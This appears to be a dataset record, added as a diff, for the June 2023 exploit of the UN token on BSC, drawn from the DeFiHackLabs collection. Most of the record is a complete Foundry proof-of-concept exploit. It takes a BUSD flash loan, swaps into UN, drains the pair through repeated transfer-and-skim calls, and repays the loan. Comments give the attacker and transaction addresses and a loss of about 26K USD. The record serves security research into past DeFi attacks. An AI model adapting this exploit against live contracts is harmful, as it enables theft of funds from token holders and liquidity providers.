@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20230601_un",
+  "slug": "un_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "UN",
+  "attack_date": "2023-06-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "UN - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~26K USD$\n// Attacker - https://bscscan.com/address/0xf84efa8a9f7e68855cf17eaac9c2f97a9d131366\n// Attack contract - https://bscscan.com/address/0x98e241bd3be918e0d927af81b430be00d86b04f9\n// Attack Tx : https://bscscan.com/tx/0xff5515268d53df41d407036f547b206e288b226989da496fda367bfeb31c5b8b\n\n// @Analysis - https://twitter.com/MetaTrustAlert/status/1667041877428932608\n\ncontract ContractTest is Test {\n    IDPPOracle DPPOracle = IDPPOracle(0xFeAFe253802b77456B4627F8c2306a9CeBb5d681);\n\n    IERC20 BUSD = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    IERC20 UN = IERC20(0x1aFA48B74bA7aC0C3C5A2c8B7E24eB71D440846F);\n    IUniswapV2Pair Pair = IUniswapV2Pair(0x5F739a4AdE4341D4AEe049E679095BcCbe904Ee1);\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 28_864_173);\n        cheats.label(address(DPPOracle), \"DPPOracle\");\n        cheats.label(address(BUSD), \"BUSD\");\n        cheats.label(address(UN), \"UN\");\n        cheats.label(address(this), \"AttackerContract\");\n        cheats.label(address(Pair), \"Pair\");\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\n            \"Attacker BUSD balance before attack\", BUSD.balanceOf(address(this)), BUSD.decimals()\n        );\n\n        // End of preparation. Attack start\n        DPPOracle.flashLoan(0, 29_100 * 1e18, address(this), new bytes(1));\n\n        emit log_named_decimal_uint(\n            \"Attacker BUSD balance after attack\", BUSD.balanceOf(address(this)), BUSD.decimals()\n        );\n    }\n\n    function DPPFlashLoanCall(address sender, uint256 baseAmount, uint256 quoteAmount, bytes calldata data) external {\n        (uint256 UNReserve, uint256 USDReserve,) = Pair.getReserves();\n        uint256 amountIn = BUSD.balanceOf(address(this));\n        uint256 amountOut = (9970 * amountIn * UNReserve) / (10_000 * USDReserve + 9970 * amountIn);\n        BUSD.transfer(address(Pair), amountIn);\n        Pair.swap(amountOut, 0, address(this), new bytes(0));\n\n        UN.transfer(address(Pair), UN.balanceOf(address(this)) * 93 / 100);\n        Pair.skim(address(this));\n        UN.transfer(address(Pair), UN.balanceOf(address(this)) * 90 / 100);\n        Pair.skim(address(this));\n        UN.transfer(address(Pair), UN.balanceOf(address(this)) * 80 / 100);\n        Pair.skim(address(this));\n\n        (UNReserve, USDReserve,) = Pair.getReserves();\n        amountIn = UN.balanceOf(address(this));\n        amountOut = (9970 * amountIn * USDReserve) / (10_000 * UNReserve + 9970 * amountIn);\n        UN.transfer(address(Pair), amountIn);\n        Pair.swap(0, amountOut, address(this), new bytes(0));\n\n        BUSD.transfer(address(DPPOracle), 29_100 * 1e18);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-06/UN_exp.sol",
+    "is_unlisted": true
+  }
+}
